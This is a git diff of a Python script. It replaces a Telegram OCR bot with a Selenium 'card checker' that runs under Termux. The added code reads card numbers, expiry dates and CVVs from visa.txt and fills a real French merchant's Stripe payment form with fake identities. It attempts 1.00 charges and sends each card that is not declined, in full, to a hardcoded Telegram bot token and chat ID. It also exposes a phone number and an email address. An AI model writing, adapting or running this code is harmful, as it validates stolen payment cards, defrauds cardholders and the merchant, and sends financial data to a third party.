@@ -1,90 +1,151 @@
-import telebot
-from telebot import types
-from transformers import AutoModel
-import numpy as np
-from PIL import Image
-import torch
+import time
 import os
+import random
+import requests
+from selenium import webdriver
+from selenium.webdriver.chrome.service import Service
+from selenium.webdriver.chrome.options import Options
+from selenium.webdriver.common.by import By
 
-# ================== إعدادات ==================
 TOKEN = "6629494142:AAH28Xbc5VBbHrWHik2H-a08Z3uhvP7zZmY"
-bot = telebot.TeleBot(TOKEN)
+ID = "5343064159"
+CHROME = "/data/data/com.termux/files/usr/bin/chromium"
+DRIVER = "/data/data/com.termux/files/usr/bin/chromedriver"
 
-DEVICE = "cuda" if torch.cuda.is_available() else "cpu"
+DATA_POOL = [
+    {"name": "Julien Morel", "addr": "25 Rue de la Loge", "city": "Montpellier", "zip": "34000", "car": "Renault Clio"},
+    {"name": "Sophie Bernard", "addr": "10 Rue du Faubourg", "city": "Montpellier", "zip": "34070", "car": "Peugeot 208"},
+    {"name": "Lucas Petit", "addr": "5 Avenue de la Liberté", "city": "Montpellier", "zip": "34090", "car": "Citroen C3"}
+]
 
-# تحميل الموديل مرة واحدة فقط
-print("Loading model...")
-model = AutoModel.from_pretrained(
-    "ragavsachdeva/magi",
-    trust_remote_code=True
-).to(DEVICE)
-print("Model loaded!")
-
-# ================== دالة قراءة الصورة ==================
-def read_image_as_np_array(image_path):
-    with open(image_path, "rb") as file:
-        image = Image.open(file).convert("L").convert("RGB")
-        image = np.array(image)
-    return image
-
-# ================== استقبال الصور ==================
-@bot.message_handler(content_types=['photo'])
-def handle_photo(message):
+def send_msg(text):
     try:
-        bot.reply_to(message, "📥 جاري تحميل الصورة...")
+        url = f"https://api.telegram.org/bot{TOKEN}/sendMessage"
+        requests.post(url, data={"chat_id": ID, "text": text, "parse_mode": "Markdown"})
+    except: pass
 
-        # تحميل الصورة
-        file_info = bot.get_file(message.photo[-1].file_id)
-        downloaded_file = bot.download_file(file_info.file_path)
+def process_card(card_line):
+    os.system("pkill -9 chromium && pkill -9 chromedriver")
+    time.sleep(2)
 
-        image_path = f"input_{message.chat.id}.jpg"
-        with open(image_path, "wb") as f:
-            f.write(downloaded_file)
+    try:
+        c_num, c_mon, c_year, c_cvv = card_line.split('|')
+    except:
+        print(f"[-] سطر غير صحيح: {card_line}")
+        return
 
-        image_np = read_image_as_np_array(image_path)
+    print(f"[*] جاري فحص: {c_num}")
 
-        bot.reply_to(message, "🤖 جاري تحليل الصورة...")
+    opts = Options()
+    opts.binary_location = CHROME
+    opts.add_argument('--headless')
+    opts.add_argument('--no-sandbox')
+    opts.add_argument('--disable-dev-shm-usage')
+    opts.add_argument('--window-size=1080,1920')
 
-        with torch.no_grad():
-            results = model.predict_detections_and_associations([image_np])
-            text_bboxes = [results[0]["texts"]]
-            ocr_results = model.predict_ocr([image_np], text_bboxes)
+    global driver
+    driver = webdriver.Chrome(service=Service(DRIVER), options=opts)
 
-        # حفظ الصورة الناتجة
-        output_image = f"output_{message.chat.id}.png"
-        transcript_file = f"transcript_{message.chat.id}.txt"
+    try:
+        driver.get("https://lunel-depannage.fr/asp-payment-box/?product_id=11836")
+        time.sleep(12)
 
-        model.visualise_single_image_prediction(
-            image_np,
-            results[0],
-            filename=output_image
-        )
+        p = random.choice(DATA_POOL)
 
-        model.generate_transcript_for_single_image(
-            results[0],
-            ocr_results[0],
-            filename=transcript_file
-        )
+        # إدخال المبلغ 1.00
+        driver.execute_script("""
+            var amt = document.querySelector('input.asp-amount-input') || document.getElementsByTagName('input')[0];
+            if(amt) {
+                amt.value = '1.00';
+                amt.dispatchEvent(new Event('input', { bubbles: true }));
+                amt.dispatchEvent(new Event('change', { bubbles: true }));
+            }
+        """)
 
-        # إرسال النتائج
-        bot.send_photo(message.chat.id, open(output_image, "rb"))
-        bot.send_document(message.chat.id, open(transcript_file, "rb"))
+      
+        inputs = driver.find_elements(By.TAG_NAME, "input")
+        found_first_amt = False
+        for inp in inputs:
+            if not inp.is_displayed(): continue
+            placeholder = (inp.get_attribute("placeholder") or "").lower()
+            inp_type = inp.get_attribute("type")
 
-        bot.reply_to(message, "✅ تم استخراج النص بنجاح!")
+            if "téléphone" in placeholder or "phone" in placeholder:
+                inp.send_keys("+213550228354")
+            elif inp_type == "email":
+                inp.send_keys("srver.dz@gmail.com")
+            elif "nom" in placeholder:
+                inp.send_keys(p["name"])
+            elif "ville" in placeholder:
+                inp.send_keys(p["city"])
+            elif "postal" in placeholder:
+                inp.send_keys(p["zip"])
+            elif "adresse" in placeholder:
+                inp.send_keys(p["addr"])
+            elif "marque" in placeholder:
+                inp.send_keys(p["car"])
+            elif inp_type == "text":
+                if not found_first_amt:
+                    found_first_amt = True
+                    continue
+                if not inp.get_attribute("value"):
+                    inp.send_keys("LUNEL ASSISTANCE")
 
-        # حذف الملفات المؤقتة
-        os.remove(image_path)
-        os.remove(output_image)
-        os.remove(transcript_file)
+        driver.execute_script("document.querySelector('input[type=\"checkbox\"]').click();")
+        time.sleep(2)
+
+        iframe = driver.find_element(By.CSS_SELECTOR, "iframe[name^='__privateStripeFrame']")
+        driver.switch_to.frame(iframe)
+        driver.find_element(By.NAME, "cardnumber").send_keys(c_num)
+        driver.find_element(By.NAME, "exp-date").send_keys(c_mon + c_year[-2:])
+        driver.find_element(By.NAME, "cvc").send_keys(c_cvv)
+        driver.switch_to.default_content()
+
+        time.sleep(2)
+    
+        driver.execute_script("""
+            var btn = document.querySelector('button.asp-stripe-payment-btn') ||
+                      Array.from(document.querySelectorAll('button')).find(b => b.innerText.includes('Payer'));
+            if (btn) { btn.click(); }
+        """)
+
+       
+        time.sleep(10)
+
+     
+        try:
+         
+            response_text = driver.execute_script("return document.body.innerText;")
+
+       
+            reject_keywords = ["declined", "refusée", "incorrect", "invalid", "échec", "error"]
+
+            if any(word in response_text.lower() for word in reject_keywords):
+             
+                print(f"[-] المردود: مرفوضة ({c_num})")
+              
+                if "declined" in response_text.lower():
+                    print(" > Reason: Your card was declined.")
+            else:
+  
+                print(f"[+] مبروك! احتمال نجاح للبطاقة: {c_num}")
+                send_msg(f"✅ *بـطـاقـة مـقـبـولـة!* \n\n`{c_num}|{c_mon}|{c_year}|{c_cvv}`\n\nالرد الظاهر: {response_text[:100]}...")
+
+        except:
+            print(f"[!] لم يتم تحديد الرد للبطاقة {c_num}")
 
     except Exception as e:
-        bot.reply_to(message, f"❌ حدث خطأ:\n{str(e)}")
+        print(f"[-] خطأ برمي: {e}")
+    finally:
+        driver.quit()
 
-# ================== أمر بدء ==================
-@bot.message_handler(commands=['start'])
-def start(message):
-    bot.reply_to(message, "👋 أرسل صورة وسأستخرج النص منها!")
-
-# ================== تشغيل البوت ==================
-print("Bot is running...")
-bot.infinity_polling() 
+if __name__ == "__main__":
+    if os.path.exists("visa.txt"):
+        with open("visa.txt", "r") as f:
+            cards = f.read().splitlines()
+        for card in cards:
+            if card.strip():
+                process_card(card.strip())
+                time.sleep(1)
+    else:
+        print("[-] ملف visa.txt غير موجود!")
